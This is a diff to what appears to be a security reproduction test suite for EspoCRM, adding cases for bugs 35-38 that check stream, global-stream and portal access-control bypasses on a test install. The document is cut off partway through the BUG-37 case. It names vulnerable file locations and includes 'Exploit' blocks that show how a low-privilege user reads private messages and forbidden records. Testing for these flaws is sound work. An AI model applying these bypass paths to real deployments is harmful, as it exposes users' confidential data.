@@ -73,6 +73,7 @@ use Espo\Core\ORM\ConfigDataProvider as OrmConfigDataProvider;
 use Espo\Core\ORM\EntityManager;
 use Espo\Core\ORM\Repository\Option\SaveOption;
 use Espo\Core\Portal\Acl\Table as PortalTable;
+use Espo\Core\Portal\Application as PortalApplication;
 use Espo\Core\Record\CreateParams;
 use Espo\Core\Record\DeleteParams;
 use Espo\Core\Record\ReadParams;
@@ -127,6 +128,7 @@ use Espo\Modules\Crm\Entities\Call;
 use Espo\Modules\Crm\Entities\Campaign;
 use Espo\Modules\Crm\Entities\CaseObj;
 use Espo\Modules\Crm\Entities\Contact;
+use Espo\Modules\Crm\Entities\Document;
 use Espo\Modules\Crm\Entities\Lead;
 use Espo\Modules\Crm\Entities\MassEmail;
 use Espo\Modules\Crm\Entities\Meeting;
@@ -139,6 +141,9 @@ use Espo\Modules\Crm\Jobs\SendEmailReminders;
 use Espo\Modules\Crm\Jobs\SubmitPopupReminders;
 use Espo\Modules\Crm\Tools\Activities\Upcoming\Params as UpcomingParams;
 use Espo\Modules\Crm\Tools\Activities\UpcomingService;
+use Espo\Modules\Crm\Tools\Lead\Convert\Params as LeadConvertParams;
+use Espo\Modules\Crm\Tools\Lead\Convert\Values as LeadConvertValues;
+use Espo\Modules\Crm\Tools\Lead\ConvertService as LeadConvertService;
 use Espo\Modules\Crm\Tools\Meeting\Service as MeetingService;
 use Espo\Modules\Crm\Tools\TargetList\OptOutService;
 use Espo\ORM\Query\Part\Condition;
@@ -160,16 +165,16 @@ use Espo\Tools\Import\Result as ImportResult;
 use Espo\Tools\Import\Service as ImportService;
 use Espo\Tools\OAuthServer\AuthorizationService as OAuthAuthorizationService;
 use Espo\Tools\OAuthServer\ClientType as OAuthClientType;
-use Espo\Tools\OAuthServer\Entities\AccessToken as OAuthAccessToken;
-use Espo\Tools\OAuthServer\Entities\AuthorizationCode as OAuthAuthorizationCode;
 use Espo\Tools\OAuthServer\Entities\Client as OAuthClient;
 use Espo\Tools\OAuthServer\Entities\ClientSecret as OAuthClientSecret;
-use Espo\Tools\OAuthServer\Entities\RefreshToken as OAuthRefreshToken;
 use Espo\Tools\OAuthServer\League\AuthorizationServerFactory as OAuthAuthorizationServerFactory;
 use Espo\Tools\OAuthServer\League\Entities\UserEntity as OAuthUserEntity;
 use Espo\Tools\Pipeline\PipelineDataProvider;
+use Espo\Tools\Stream\GlobalRecordService as GlobalStreamRecordService;
 use Espo\Tools\Stream\Jobs\ControlFollowers;
+use Espo\Tools\Stream\RecordService as StreamRecordService;
 use Espo\Tools\Stream\Service as StreamService;
+use Espo\Tools\Stream\UserRecordService as UserStreamRecordService;
 use Espo\Tools\UserSecurity\Password\Jobs\SendAccessInfo;
 use Espo\Tools\UserSecurity\Password\RecoveryService as PasswordRecoveryService;
 use Espo\Tools\UserSecurity\Password\Service as PasswordService;
@@ -193,7 +198,7 @@ use Symfony\Component\Mime\Email as SymfonyMimeEmail;
 use Symfony\Component\Mime\RawMessage;
 
 /**
- * Self-contained real-MariaDB reproduction suite for the 34 confirmed live HEAD bugs.
+ * Self-contained real-MariaDB reproduction suite for the 38 confirmed live HEAD bugs.
  *
  * Boots an isolated installed EspoCRM copy via the real Installer lifecycle against
  * a fresh MariaDB schema, creates real database entities, invokes real EspoCRM
@@ -239,6 +244,10 @@ const BUG_31_ID = 'BUG-31-activities-upcoming-cross-user-acl-bypass';
 const BUG_32_ID = 'BUG-32-merge-links-bypass-acl-and-portal-cross-tenant';
 const BUG_33_ID = 'BUG-33-meeting-call-get-attendees-swapped-acl-args';
 const BUG_34_ID = 'BUG-34-fulltext-and-globalsearch-bypass-field-read-acl';
+const BUG_35_ID = 'BUG-35-user-stream-cross-user-and-own-acl-bypass';
+const BUG_36_ID = 'BUG-36-global-stream-leaks-read-no-related-and-emails';
+const BUG_37_ID = 'BUG-37-portal-note-create-stream-no-bypass';
+const BUG_38_ID = 'BUG-38-lead-convert-hijacks-unrelated-activities-and-edit-no-acl';
 
 const ALL_BUG_IDS = [
     BUG_01_ID,
@@ -275,6 +284,10 @@ const ALL_BUG_IDS = [
     BUG_32_ID,
     BUG_33_ID,
     BUG_34_ID,
+    BUG_35_ID,
+    BUG_36_ID,
+    BUG_37_ID,
+    BUG_38_ID,
 ];
 
 const BUG_SOURCE_FILES = [
@@ -343,6 +356,14 @@ const BUG_SOURCE_FILES = [
     BUG_34_ID => 'application/Espo/Core/Select/Text/Applier.php:71-103,173-188; '
         . 'application/Espo/Core/Select/Text/FullTextSearch/DefaultDataComposer.php:52-119; '
         . 'application/Espo/Tools/GlobalSearch/Service.php:178-246',
+    BUG_35_ID => 'application/Espo/Tools/Stream/UserRecordService.php:79-116,126-153,437-478; '
+        . 'application/Espo/Tools/Stream/RecordService/QueryHelper.php:123-244; '
+        . 'application/Espo/Tools/Stream/NoteAccessControl.php:44-98',
+    BUG_36_ID => 'application/Espo/Tools/Stream/GlobalRecordService.php:70-146,212-237,378-405; '
+        . 'application/Espo/Tools/Stream/RecordService/QueryHelper.php:255-284',
+    BUG_37_ID => 'application/Espo/Classes/AclPortal/Note/AccessChecker.php:67-83; '
+        . 'application/Espo/Classes/RecordHooks/Note/BeforeCreate.php:138-155',
+    BUG_38_ID => 'application/Espo/Modules/Crm/Tools/Lead/ConvertService.php:85-121,419-520,546-565',
 ];
 
 /**
@@ -448,6 +469,40 @@ function reproBootAuthenticatedApp(
         $reason = (string) ($result->getFailReason() ?? 'unknown');
 
         throw new RuntimeException("Authentication failed for user '{$userName}': {$reason}");
+    }
+
+    return $app;
+}
+
+/**
+ * Boot a fresh PortalApplication and authenticate a real Portal user through Authentication::login().
+ */
+function reproBootAuthenticatedPortalApp(
+    ApplicationParams $applicationParams,
+    string $portalId,
+    string $userName,
+    string $password,
+): PortalApplication {
+    $app = new PortalApplication($portalId, $applicationParams);
+
+    $authData = AuthenticationData::create()
+        ->withUsername($userName)
+        ->withPassword($password);
+
+    $psrRequest = (new ServerRequestFactory())->createServerRequest('POST', '/portal-api/v1/App/user', [
+        'REMOTE_ADDR' => '127.0.0.1',
+        'REQUEST_TIME_FLOAT' => microtime(true),
+    ]);
+    $request = new RequestWrapper($psrRequest);
+    $response = new ResponseWrapper(new Response());
+
+    $auth = $app->getInjectableFactory()->create(Authentication::class);
+    $result = $auth->login($authData, $request, $response);
+
+    if (!$result->isSuccess()) {
+        $reason = (string) ($result->getFailReason() ?? 'unknown');
+
+        throw new RuntimeException("Portal authentication failed for user '{$userName}': {$reason}");
     }
 
     return $app;
@@ -9571,6 +9626,928 @@ function runBug34FullTextAndGlobalSearchBypassFieldReadAcl(
     ];
 }
 
+/**
+ * BUG-35: `Tools\Stream\UserRecordService::find()` and `findOwn()` evaluate queries and
+ * `noteAccessControl->apply($e, $user)` under the TARGET user's identity rather than the
+ * CALLER (`$this->user`), and `findOwn()` applies zero parent/target/internal ACL filters —
+ * leaking private DMs, non-member team posts, `read=no` record streams, and `read=no` field audits.
+ *
+ * @return array<string, mixed>
+ */
+function runBug35UserStreamCrossUserAndOwnAclBypass(
+    Application $setupApp,
+    ApplicationParams $applicationParams,
+): array {
+    $sourceFile = BUG_SOURCE_FILES[BUG_35_ID];
+
+    /** @var EntityManager $em */
+    $em = $setupApp->getContainer()->getByClass(EntityManager::class);
+    /** @var StreamService $streamService */
+    $streamService = $setupApp->getInjectableFactory()->create(StreamService::class);
+
+    $secretTeam = $em->createEntity(Team::ENTITY_TYPE, ['name' => 'BUG35_SECRET_EXEC_TEAM']);
+
+    $targetUser = reproCreateRegularUserWithRole($setupApp, 'repro_bug35_target', 'Bug35Target!123', [
+        Account::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all', 'stream' => 'all'],
+        Opportunity::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all', 'stream' => 'all'],
+    ]);
+    $targetUser->set('teamsIds', [$secretTeam->getId()]);
+    $em->saveEntity($targetUser);
+
+    $thirdUser = reproCreateRegularUserWithRole($setupApp, 'repro_bug35_third', 'Bug35Third!123', []);
+
+    $callerName = 'repro_bug35_caller';
+    $callerPass = 'Bug35Caller!123';
+    $callerUser = reproCreateRegularUserWithRole($setupApp, $callerName, $callerPass, [
+        Account::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all', 'stream' => 'all'],
+        Opportunity::ENTITY_TYPE => ['create' => 'no', 'read' => 'no', 'edit' => 'no', 'stream' => 'no'],
+        User::ENTITY_TYPE => ['read' => 'all'],
+    ], [
+        'userPermission' => 'all',
+        Role::FIELD_FIELD_DATA => (object) [
+            Account::ENTITY_TYPE => (object) [
+                'description' => (object) ['read' => 'no', 'edit' => 'no'],
+            ],
+        ],
+    ]);
+
+    $sharedAccount = $em->createEntity(Account::ENTITY_TYPE, [
+        'name' => 'BUG35 Shared Account',
+        'description' => 'BUG35_OLD_DESC',
+    ]);
+    $secretOpp = $em->createEntity(Opportunity::ENTITY_TYPE, [
+        'name' => 'BUG35 Confidential Executive Opportunity',
+    ]);
+
+    $streamService->followEntity($secretOpp, $targetUser->getId());
+    $streamService->followEntity($sharedAccount, $targetUser->getId());
+    $streamService->followEntity($sharedAccount, $callerUser->getId());
+
+    $createdByTarget = [SaveOption::CREATED_BY_ID => $targetUser->getId()];
+    $createdByCaller = [SaveOption::CREATED_BY_ID => $callerUser->getId()];
+
+    // 1. Stream post on read=no / stream=no Opportunity created by targetUser.
+    $secretOppNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_POST,
+        'parentType' => Opportunity::ENTITY_TYPE,
+        'parentId' => $secretOpp->getId(),
+        'post' => 'BUG35_SECRET_OPP_STREAM_NOTE',
+    ], $createdByTarget);
+
+    // 2a. Private inbound direct message (targetType=users) addressed ONLY to targetUser (tests buildPostedToUserQuery).
+    $privateDmNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_POST,
+        'targetType' => Note::TARGET_USERS,
+        'usersIds' => [$targetUser->getId()],
+        'post' => 'BUG35_PRIVATE_DM_TO_TARGET',
+    ]);
+
+    // 2b. Private outbound direct message authored by targetUser to $thirdUser (tests findOwn & buildPostedByUserQuery).
+    $targetOutboundDmNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_POST,
+        'targetType' => Note::TARGET_USERS,
+        'usersIds' => [$thirdUser->getId()],
+        'post' => 'BUG35_TARGET_OUTBOUND_DM',
+    ], $createdByTarget);
+
+    // 3a. Private team post authored by targetUser targeting $secretTeam (caller not a member).
+    $secretTeamNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_POST,
+        'targetType' => Note::TARGET_TEAMS,
+        'teamsIds' => [$secretTeam->getId()],
+        'post' => 'BUG35_PRIVATE_TEAM_POST',
+    ], $createdByTarget);
+
+    // 3b. Private team post authored by someone ELSE (createdById != targetUser) targeting $secretTeam
+    // so QueryHelper::buildPostedToTeamsQuery() (which filters createdById != $user->getId()) is exercised directly.
+    $otherMemberSecretTeamNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_POST,
+        'targetType' => Note::TARGET_TEAMS,
+        'teamsIds' => [$secretTeam->getId()],
+        'post' => 'BUG35_OTHER_MEMBER_TEAM_POST',
+    ]);
+
+    // 4. Audited Update note on readable Account containing read=no `description` was/became values.
+    $secretAuditValue = 'BUG35_FORBIDDEN_DESCRIPTION_VALUE';
+    $auditNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_UPDATE,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $sharedAccount->getId(),
+        'data' => (object) [
+            'fields' => ['description'],
+            'attributes' => (object) [
+                'was' => (object) ['description' => 'BUG35_OLD_DESC'],
+                'became' => (object) ['description' => $secretAuditValue],
+            ],
+        ],
+    ], $createdByTarget);
+
+    // 5. Positive control: caller's own post on readable Account.
+    $callerOwnPost = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_POST,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $sharedAccount->getId(),
+        'post' => 'BUG35_CALLER_OWN_PUBLIC_POST',
+    ], $createdByCaller);
+
+    $callerApp = reproBootAuthenticatedApp($applicationParams, $callerName, $callerPass);
+    /** @var Acl $callerAcl */
+    $callerAcl = $callerApp->getContainer()->getByClass(Acl::class);
+    $aclSanityOk = !$callerAcl->checkScope(Opportunity::ENTITY_TYPE, Table::ACTION_READ)
+        && !$callerAcl->checkField(Account::ENTITY_TYPE, 'description');
+
+    /** @var StreamRecordService $recordStreamSvc */
+    $recordStreamSvc = $callerApp->getInjectableFactory()->create(StreamRecordService::class);
+    /** @var UserStreamRecordService $userStreamSvc */
+    $userStreamSvc = $callerApp->getInjectableFactory()->create(UserStreamRecordService::class);
+
+    $searchParams = SearchParams::create()->withMaxSize(50);
+
+    // Positive control A: Account's own stream redacts `description` for caller.
+    $accStream = $recordStreamSvc->find(Account::ENTITY_TYPE, $sharedAccount->getId(), $searchParams);
+    $accStreamRedacted = false;
+    foreach ($accStream->getCollection() as $n) {
+        if ($n->getId() === $auditNote->getId()) {
+            $json = json_encode($n->getData(), JSON_THROW_ON_ERROR);
+            $accStreamRedacted = !str_contains($json, $secretAuditValue);
+        }
+    }
+
+    // Positive control B: Caller can read their own user stream & own notes.
+    $ownFindIds = [];
+    foreach ($userStreamSvc->find($callerUser->getId(), $searchParams)->getCollection() as $n) {
+        $ownFindIds[] = $n->getId();
+    }
+    $ownFindOwnIds = [];
+    foreach ($userStreamSvc->findOwn($callerUser->getId(), $searchParams)->getCollection() as $n) {
+        $ownFindOwnIds[] = $n->getId();
+    }
+    $callerSelfOk = in_array($callerOwnPost->getId(), $ownFindIds, true)
+        && in_array($callerOwnPost->getId(), $ownFindOwnIds, true);
+
+    // Exploit A: UserRecordService::find($targetId)
+    $findThrewForbidden = false;
+    $findLeakedOpp = false;
+    $findLeakedDm = false;
+    $findLeakedOutboundDm = false;
+    $findLeakedTeam = false;
+    $findLeakedOtherTeam = false;
+    $findLeakedAudit = false;
+    try {
+        $targetFind = $userStreamSvc->find($targetUser->getId(), $searchParams);
+        foreach ($targetFind->getCollection() as $n) {
+            if ($n->getId() === $secretOppNote->getId()) {
+                $findLeakedOpp = true;
+            }
+            if ($n->getId() === $privateDmNote->getId()) {
+                $findLeakedDm = true;
+            }
+            if ($n->getId() === $targetOutboundDmNote->getId()) {
+                $findLeakedOutboundDm = true;
+            }
+            if ($n->getId() === $secretTeamNote->getId()) {
+                $findLeakedTeam = true;
+            }
+            if ($n->getId() === $otherMemberSecretTeamNote->getId()) {
+                $findLeakedOtherTeam = true;
+            }
+            if ($n->getId() === $auditNote->getId()) {
+                $json = json_encode($n->getData(), JSON_THROW_ON_ERROR);
+                if (str_contains($json, $secretAuditValue)) {
+                    $findLeakedAudit = true;
+                }
+            }
+        }
+    } catch (Forbidden) {
+        $findThrewForbidden = true;
+    }
+
+    // Exploit B: UserRecordService::findOwn($targetId)
+    $findOwnThrewForbidden = false;
+    $findOwnLeakedOpp = false;
+    $findOwnLeakedOutboundDm = false;
+    $findOwnLeakedTeam = false;
+    $findOwnLeakedAudit = false;
+    try {
+        $targetFindOwn = $userStreamSvc->findOwn($targetUser->getId(), $searchParams);
+        foreach ($targetFindOwn->getCollection() as $n) {
+            if ($n->getId() === $secretOppNote->getId()) {
+                $findOwnLeakedOpp = true;
+            }
+            if ($n->getId() === $targetOutboundDmNote->getId()) {
+                $findOwnLeakedOutboundDm = true;
+            }
+            if ($n->getId() === $secretTeamNote->getId()) {
+                $findOwnLeakedTeam = true;
+            }
+            if ($n->getId() === $auditNote->getId()) {
+                $json = json_encode($n->getData(), JSON_THROW_ON_ERROR);
+                if (str_contains($json, $secretAuditValue)) {
+                    $findOwnLeakedAudit = true;
+                }
+            }
+        }
+    } catch (Forbidden) {
+        $findOwnThrewForbidden = true;
+    }
+
+    $controlsOk = $aclSanityOk && $accStreamRedacted && $callerSelfOk;
+    $anyLeak = $findLeakedOpp
+        || $findLeakedDm
+        || $findLeakedOutboundDm
+        || $findLeakedTeam
+        || $findLeakedOtherTeam
+        || $findLeakedAudit
+        || $findOwnLeakedOpp
+        || $findOwnLeakedOutboundDm
+        || $findOwnLeakedTeam
+        || $findOwnLeakedAudit;
+
+    if (!$controlsOk) {
+        $status = 'ERROR';
+    } elseif ($anyLeak) {
+        $status = 'REPRODUCED';
+    } else {
+        $status = 'FIXED';
+    }
+
+    return [
+        'bugId' => BUG_35_ID,
+        'status' => $status,
+        'expected' => 'Caller reads own stream and redacted Account stream (positive controls), while '
+            . 'UserRecordService::find($targetId) and findOwn($targetId) must NOT leak read=no Opportunity '
+            . 'notes, inbound/outbound private DMs, non-member team posts, or unredacted read=no audited field values.',
+        'actual' => sprintf(
+            'controls(acl=%s, accRedacted=%s, selfStream=%s); '
+            . 'find[forbidden=%s, opp=%s, dm=%s, outDm=%s, team=%s, otherTeam=%s, audit=%s]; '
+            . 'findOwn[forbidden=%s, opp=%s, outDm=%s, team=%s, audit=%s].',
+            $aclSanityOk ? 'YES' : 'NO',
+            $accStreamRedacted ? 'YES' : 'NO',
+            $callerSelfOk ? 'YES' : 'NO',
+            $findThrewForbidden ? 'YES' : 'NO',
+            $findLeakedOpp ? 'YES' : 'NO',
+            $findLeakedDm ? 'YES' : 'NO',
+            $findLeakedOutboundDm ? 'YES' : 'NO',
+            $findLeakedTeam ? 'YES' : 'NO',
+            $findLeakedOtherTeam ? 'YES' : 'NO',
+            $findLeakedAudit ? 'YES' : 'NO',
+            $findOwnThrewForbidden ? 'YES' : 'NO',
+            $findOwnLeakedOpp ? 'YES' : 'NO',
+            $findOwnLeakedOutboundDm ? 'YES' : 'NO',
+            $findOwnLeakedTeam ? 'YES' : 'NO',
+            $findOwnLeakedAudit ? 'YES' : 'NO',
+        ),
+        'evidence' => [
+            'aclSanityOk' => $aclSanityOk,
+            'accStreamRedacted' => $accStreamRedacted,
+            'callerSelfOk' => $callerSelfOk,
+            'findThrewForbidden' => $findThrewForbidden,
+            'findLeakedOpp' => $findLeakedOpp,
+            'findLeakedDm' => $findLeakedDm,
+            'findLeakedOutboundDm' => $findLeakedOutboundDm,
+            'findLeakedTeam' => $findLeakedTeam,
+            'findLeakedOtherTeam' => $findLeakedOtherTeam,
+            'findLeakedAudit' => $findLeakedAudit,
+            'findOwnThrewForbidden' => $findOwnThrewForbidden,
+            'findOwnLeakedOpp' => $findOwnLeakedOpp,
+            'findOwnLeakedOutboundDm' => $findOwnLeakedOutboundDm,
+            'findOwnLeakedTeam' => $findOwnLeakedTeam,
+            'findOwnLeakedAudit' => $findOwnLeakedAudit,
+        ],
+        'sourceFile' => $sourceFile,
+    ];
+}
+
+/**
+ * BUG-36: `Tools\Stream\GlobalRecordService::find()` never applies `Helper::getIgnoreScopeList()`
+ * and `checkAccess()` checks only `parent` (never `related`), leaking `read=no` related records
+ * (`Opportunity`) and `EmailReceived`/`EmailSent` subjects & bodies attached to readable `Account`s.
+ *
+ * @return array<string, mixed>
+ */
+function runBug36GlobalStreamLeaksReadNoRelatedAndEmails(
+    Application $setupApp,
+    ApplicationParams $applicationParams,
+): array {
+    $sourceFile = BUG_SOURCE_FILES[BUG_36_ID];
+
+    /** @var EntityManager $em */
+    $em = $setupApp->getContainer()->getByClass(EntityManager::class);
+
+    $viewerName = 'repro_bug36_viewer';
+    $viewerPass = 'Bug36Viewer!123';
+    reproCreateRegularUserWithRole($setupApp, $viewerName, $viewerPass, [
+        'GlobalStream' => true,
+        Account::ENTITY_TYPE => ['read' => 'all', 'stream' => 'all'],
+        Contact::ENTITY_TYPE => ['read' => 'all', 'stream' => 'all'],
+        Opportunity::ENTITY_TYPE => ['read' => 'no', 'stream' => 'no'],
+        Email::ENTITY_TYPE => ['read' => 'no', 'stream' => 'no'],
+    ]);
+
+    $account = $em->createEntity(Account::ENTITY_TYPE, ['name' => 'BUG36 Visible Account']);
+    $visibleContact = $em->createEntity(Contact::ENTITY_TYPE, [
+        'firstName' => 'Bug36',
+        'lastName' => 'VisibleContact',
+        'accountId' => $account->getId(),
+    ]);
+    $secretOpp = $em->createEntity(Opportunity::ENTITY_TYPE, [
+        'name' => 'BUG36_FORBIDDEN_OPP_SECRET',
+        'accountId' => $account->getId(),
+    ]);
+    $secretEmail = $em->createEntity(Email::ENTITY_TYPE, [
+        'name' => 'BUG36_CONFIDENTIAL_EMAIL_SUBJECT',
+        'status' => Email::STATUS_ARCHIVED,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $account->getId(),
+    ]);
+
+    // 1. Forbidden related Opportunity note (read=no).
+    $secretOppNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_CREATE_RELATED,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $account->getId(),
+        'relatedType' => Opportunity::ENTITY_TYPE,
+        'relatedId' => $secretOpp->getId(),
+    ]);
+
+    // 2. Forbidden EmailReceived note (Email read=no).
+    $secretEmailNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_EMAIL_RECEIVED,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $account->getId(),
+        'relatedType' => Email::ENTITY_TYPE,
+        'relatedId' => $secretEmail->getId(),
+        'post' => 'BUG36_CONFIDENTIAL_EMAIL_BODY',
+        'data' => (object) [
+            'emailId' => $secretEmail->getId(),
+            'emailName' => 'BUG36_CONFIDENTIAL_EMAIL_SUBJECT',
+        ],
+    ]);
+
+    // 3. Positive control note created LAST (highest number, evaluated first in DESC GlobalStream)
+    // so a naive checkAccess()-only fix poisoning parent $allowList still reports REPRODUCED instead of ERROR.
+    $visibleContactNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_CREATE_RELATED,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $account->getId(),
+        'relatedType' => Contact::ENTITY_TYPE,
+        'relatedId' => $visibleContact->getId(),
+    ]);
+
+    $viewerApp = reproBootAuthenticatedApp($applicationParams, $viewerName, $viewerPass);
+    /** @var Acl $viewerAcl */
+    $viewerAcl = $viewerApp->getContainer()->getByClass(Acl::class);
+    $aclSanityOk = $viewerAcl->checkScope('GlobalStream')
+        && $viewerAcl->checkScope(Account::ENTITY_TYPE, Table::ACTION_STREAM)
+        && !$viewerAcl->checkScope(Opportunity::ENTITY_TYPE, Table::ACTION_READ)
+        && !$viewerAcl->checkScope(Email::ENTITY_TYPE, Table::ACTION_READ);
+
+    $searchParams = SearchParams::create()->withMaxSize(50);
+
+    // Positive control A: Account's own record stream properly hides Opportunity & Email notes.
+    /** @var StreamRecordService $recordStreamSvc */
+    $recordStreamSvc = $viewerApp->getInjectableFactory()->create(StreamRecordService::class);
+    $accStreamIds = [];
+    foreach ($recordStreamSvc->find(Account::ENTITY_TYPE, $account->getId(), $searchParams)->getCollection() as $n) {
+        $accStreamIds[] = $n->getId();
+    }
+    $accStreamControlOk = in_array($visibleContactNote->getId(), $accStreamIds, true)
+        && !in_array($secretOppNote->getId(), $accStreamIds, true)
+        && !in_array($secretEmailNote->getId(), $accStreamIds, true);
+
+    // Exploit: GlobalStream::find().
+    /** @var GlobalStreamRecordService $globalStreamSvc */
+    $globalStreamSvc = $viewerApp->getInjectableFactory()->create(GlobalStreamRecordService::class);
+    $globalCollection = $globalStreamSvc->find($searchParams);
+    $globalIds = [];
+    $leakedOppName = false;
+    $leakedEmailBodyOrSubject = false;
+    foreach ($globalCollection->getCollection() as $n) {
+        $globalIds[] = $n->getId();
+        if ($n->getId() === $secretOppNote->getId()) {
+            $leakedOppName = (string) $n->get('relatedName') === 'BUG36_FORBIDDEN_OPP_SECRET';
+        }
+        if ($n->getId() === $secretEmailNote->getId()) {
+            $postStr = (string) $n->get('post');
+            $dataJson = json_encode($n->getData(), JSON_THROW_ON_ERROR);
+            $leakedEmailBodyOrSubject = str_contains($postStr, 'BUG36_CONFIDENTIAL_EMAIL_BODY')
+                || str_contains($dataJson, 'BUG36_CONFIDENTIAL_EMAIL_SUBJECT');
+        }
+    }
+
+    $globalVisibleContactOk = in_array($visibleContactNote->getId(), $globalIds, true);
+    $globalLeakedOpp = in_array($secretOppNote->getId(), $globalIds, true);
+    $globalLeakedEmail = in_array($secretEmailNote->getId(), $globalIds, true);
+
+    $controlsOk = $aclSanityOk && $accStreamControlOk && $globalVisibleContactOk;
+
+    if (!$controlsOk) {
+        $status = 'ERROR';
+    } elseif ($globalLeakedOpp || $globalLeakedEmail) {
+        $status = 'REPRODUCED';
+    } else {
+        $status = 'FIXED';
+    }
+
+    return [
+        'bugId' => BUG_36_ID,
+        'status' => $status,
+        'expected' => 'Account record stream and GlobalStream both return readable Contact related note '
+            . '(positive controls), while GlobalStream must NOT return read=no Opportunity or EmailReceived notes.',
+        'actual' => sprintf(
+            'controls(acl=%s, accStreamOk=%s, globalVisibleContact=%s); '
+            . 'globalLeaks[oppNote=%s(name=%s), emailNote=%s(bodyOrSubj=%s)].',
+            $aclSanityOk ? 'YES' : 'NO',
+            $accStreamControlOk ? 'YES' : 'NO',
+            $globalVisibleContactOk ? 'YES' : 'NO',
+            $globalLeakedOpp ? 'YES' : 'NO',
+            $leakedOppName ? 'YES' : 'NO',
+            $globalLeakedEmail ? 'YES' : 'NO',
+            $leakedEmailBodyOrSubject ? 'YES' : 'NO',
+        ),
+        'evidence' => [
+            'aclSanityOk' => $aclSanityOk,
+            'accStreamControlOk' => $accStreamControlOk,
+            'globalVisibleContactOk' => $globalVisibleContactOk,
+            'globalLeakedOpp' => $globalLeakedOpp,
+            'leakedOppName' => $leakedOppName,
+            'globalLeakedEmail' => $globalLeakedEmail,
+            'leakedEmailBodyOrSubject' => $leakedEmailBodyOrSubject,
+        ],
+        'sourceFile' => $sourceFile,
+    ];
+}
+
+/**
+ * BUG-37: `Classes\AclPortal\Note\AccessChecker::checkEntityCreate()` falls through to
+ * `defaultAccessChecker->checkEntityCreate()` when `checkEntityStream($user, $parent)` returns
+ * false — and mandatory `Note.create = yes` in `aclPortal.json` unconditionally returns `true`,
+ * allowing Portal users to post stream notes onto `stream=no` Cases.
+ *
+ * @return array<string, mixed>
+ */
+function runBug37PortalNoteCreateStreamNoBypass(
+    Application $setupApp,
+    ApplicationParams $applicationParams,
+): array {
+    $sourceFile = BUG_SOURCE_FILES[BUG_37_ID];
+
+    /** @var EntityManager $em */
+    $em = $setupApp->getContainer()->getByClass(EntityManager::class);
+    /** @var Config $config */
+    $config = $setupApp->getContainer()->getByClass(Config::class);
+    $pdo = $em->getPDO();
+    $passwordHash = new PasswordHash($config);
+
+    $account = $em->createEntity(Account::ENTITY_TYPE, ['name' => 'BUG37 Portal Account']);
+    $contact = $em->createEntity(Contact::ENTITY_TYPE, [
+        'firstName' => 'Bug37',
+        'lastName' => 'PortalContact',
+        'accountId' => $account->getId(),
+    ]);
+    $case = $em->createEntity(CaseObj::ENTITY_TYPE, [
+        'name' => 'BUG37 Stream-Disabled Case',
+        'accountId' => $account->getId(),
+    ]);
+
+    $portalRole = $em->createEntity(PortalRole::ENTITY_TYPE, [
+        'name' => 'repro_bug37_portal_role',
+        'data' => (object) [
+            Account::ENTITY_TYPE => (object) [
+                Table::ACTION_READ => PortalTable::LEVEL_ACCOUNT,
+                Table::ACTION_EDIT => Table::LEVEL_NO,
+                Table::ACTION_STREAM => PortalTable::LEVEL_ACCOUNT,
+            ],
+            CaseObj::ENTITY_TYPE => (object) [
+                Table::ACTION_READ => PortalTable::LEVEL_ACCOUNT,
+                Table::ACTION_EDIT => Table::LEVEL_NO,
+                Table::ACTION_STREAM => Table::LEVEL_NO,
+            ],
+        ],
+    ]);
+
+    $portal = $em->createEntity(Portal::ENTITY_TYPE, [
+        'name' => 'BUG37 Portal',
+        'isActive' => true,
+        'customId' => 'bug37portal',
+        'portalRolesIds' => [$portalRole->getId()],
+    ]);
+
+    $portalUserName = 'repro_bug37_portal_user';
+    $portalPass = 'Bug37Portal!123';
+    $em->createEntity(User::ENTITY_TYPE, [
+        User::FIELD_USER_NAME => $portalUserName,
+        'firstName' => 'Bug37',
+        'lastName' => 'Customer',
+        User::FIELD_PASSWORD => $passwordHash->hash($portalPass),
+        User::FIELD_TYPE => User::TYPE_PORTAL,
+        User::FIELD_IS_ACTIVE => true,
+        'contactId' => $contact->getId(),
+        'accountsIds' => [$account->getId()],
+        'portalsIds' => [$portal->getId()],
+        'portalRolesIds' => [$portalRole->getId()],
+    ]);
+
+    // Internal parity sanity check: internal regular user with Case stream=no MUST be blocked.
+    $internalUserName = 'repro_bug37_internal';
+    $internalPass = 'Bug37Internal!123';
+    reproCreateRegularUserWithRole($setupApp, $internalUserName, $internalPass, [
+        CaseObj::ENTITY_TYPE => ['read' => 'all', 'edit' => 'no', 'stream' => 'no'],
+    ]);
+    $internalApp = reproBootAuthenticatedApp($applicationParams, $internalUserName, $internalPass);
+    $internalNoteSvc = $internalApp->getContainer()->getByClass(ServiceContainer::class)->get(Note::ENTITY_TYPE);
+    $internalBlocked = false;
+    try {
+        $internalNoteSvc->create((object) [
+            'type' => Note::TYPE_POST,
+            'parentType' => CaseObj::ENTITY_TYPE,
+            'parentId' => $case->getId(),
+            'post' => 'BUG37_INTERNAL_SHOULD_FAIL',
+        ], CreateParams::create());
+    } catch (Forbidden) {
+        $internalBlocked = true;
+    }
+
+    // Boot genuine PortalApplication as the Portal user.
+    $portalApp = reproBootAuthenticatedPortalApp($applicationParams, $portal->getId(), $portalUserName, $portalPass);
+    /** @var Acl $portalAcl */
+    $portalAcl = $portalApp->getContainer()->getByClass(Acl::class);
+    $portalCanStreamAccount = $portalAcl->checkEntityStream($account);
